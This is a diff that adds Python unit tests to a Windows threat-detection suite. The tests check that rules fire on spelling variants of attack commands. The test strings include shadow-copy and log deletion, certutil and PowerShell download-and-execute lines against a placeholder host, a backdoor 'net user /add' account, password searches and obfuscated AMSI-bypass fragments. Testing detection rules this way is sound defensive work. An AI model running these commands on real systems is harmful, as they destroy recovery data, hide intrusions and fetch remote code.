@@ -40,5 +40,70 @@ class SysmonEventsFromBothCollectors(DetectionTestCase):
         self.assertFires("High Query Volume", query)
 
 
+class CommandVariants(DetectionTestCase):
+    """The same command, spelled the way Windows logs it or a caller varies it."""
+
+    def check(self, rule, *commands, **kwargs):
+        for command in commands:
+            with self.subTest(rule=rule, command=command):
+                self.assertFires(rule, process(command, **kwargs))
+
+    def test_shadow_copies(self):
+        self.check("Shadow Copy", "vssadmin delete shadows /all",
+                   r'"C:\Windows\system32\vssadmin.exe" delete shadows /all /quiet',
+                   "vssadmin.exe  Delete   Shadows /All", 'cmd /c v^ssadmin d""elete shadows',
+                   "wmic.exe shadowcopy delete", 'wmic shadowcopy where "ID=1" delete',
+                   "wbadmin.exe delete catalog -quiet", "bcdedit.exe /set {default} recoveryenabled no")
+
+    def test_suspicious_process(self):
+        self.check("Suspicious Process Execution", "net user eve P@ss /add", "net.exe user eve P@ss /add",
+                   r"C:\Windows\system32\net1 user eve P@ss /add", "whoami.exe /all", '"whoami"  /all',
+                   "certutil.exe -urlcache -split -f http://x/a", "certutil -split -f -urlcache http://x/a",
+                   "certutil /urlcache /f http://x/a")
+
+    def test_indicator_removal(self):
+        self.check("Indicator Removal", r'"C:\Windows\System32\wevtutil.exe" cl Security', "wevtutil  cl  System",
+                   r"cmd /c del /q C:\logs\*.log", r"powershell Remove-Item -Force C:\logs\*.log")
+
+    def test_registry_run_keys(self):
+        run = r"HKCU\Software\Microsoft\Windows\CurrentVersion"
+        self.check("Registry Run Key", rf'"C:\Windows\system32\reg.exe" add {run}\Run /v a /d b',
+                   rf"reg  add {run}\RunOnce /v a", rf'r^eg add "{run}\Run"',
+                   r"powershell Set-ItemProperty HKCU:\Software\Microsoft\Windows\CurrentVersion\Run a b",
+                   r"powershell New-ItemProperty -Path HKCU:/Software/Microsoft/Windows/CurrentVersion/Run -Name a")
+        self.assertSilent("Registry Run Key",
+                          process(r"reg add HKCU\Software\Demo /v a /d C:\Windows\System32\rundll32.exe"))
+
+    def test_lateral_movement_and_wmi(self):
+        self.check("Remote Service Execution", r"copy a.exe \\srv01\admin$\a.exe", r"sc.exe \\srv01 create x",
+                   r'"C:\Windows\System32\sc.exe" \\srv01 start x', r"C:\Windows\PSEXESVC.exe")
+        self.check("Living-off-the-Land", 'wmic /node:10.0.0.5 process call create "calc"',
+                   "wmic.exe process call create calc")
+
+    def test_credential_search(self):
+        self.check("Unsecured Credential Search", "findstr /si password *.txt", "findstr /S /I /M password *.xml",
+                   'findstr.exe /si "password" *.ini', "cmdkey.exe /list")
+
+    def test_powershell_arguments(self):
+        self.check("Suspicious PowerShell", "powershell -ec SQBFAFgA", "powershell /enc SQBFAFgA",
+                   "powershell -EnCo SQBFAFgA", "powershell -w 1 -c x", "powershell -exec bypass -f a.ps1",
+                   "powershell -ep   bypass -f a.ps1", "powershell -c irm http://x | iex",
+                   "powershell -c iex (irm http://x)", "powershell -c i`ex $x", "p^owershell -enc SQBFAFgA",
+                   "pwsh.exe -enc SQBFAFgA")
+        self.assertSilent("Suspicious PowerShell", process("powershell -File C:\\scripts\\backup.ps1"))
+        self.check("PowerShell Downgrade", "powershell -v 2 -c x", "powershell -ver 2.0 -c x",
+                   'powershell -version "2" -c x', "powershell /version 2 -c x")
+        self.check("AMSI Bypass", "powershell -c [Ref].Assembly.GetType('x.Am'+'siUt'+'ils')",
+                   "powershell -c [x.'am`siInit`Failed']")
+
+    def test_discovery_burst_counts_programs_run_by_full_path(self):
+        self.assertFires("Discovery Command Burst",
+                         *[process(c) for c in (r'"C:\Windows\system32\ipconfig.exe" /all', "arp.exe  -a",
+                                                "net.exe user", "route.exe print")])
+
+    def test_order_matters_so_unrelated_words_do_not_match(self):
+        self.assertSilent("Suspicious Process Execution", process("tool /add net user"))
+
+
 if __name__ == "__main__":
     unittest.main()
